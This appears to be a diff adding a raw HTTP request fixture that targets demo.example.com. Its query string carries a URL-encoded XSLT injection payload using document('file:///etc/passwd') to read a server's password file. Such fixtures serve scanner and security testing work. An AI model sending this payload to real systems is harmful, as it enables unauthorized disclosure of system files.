@@ -1,0 +1,4 @@
+GET /a?q=<xsl:value-of%0aselect%3D"document('file:///etc/passwd')"/> HTTP/1.1
+Host: demo.example.com
+Connection: close
+
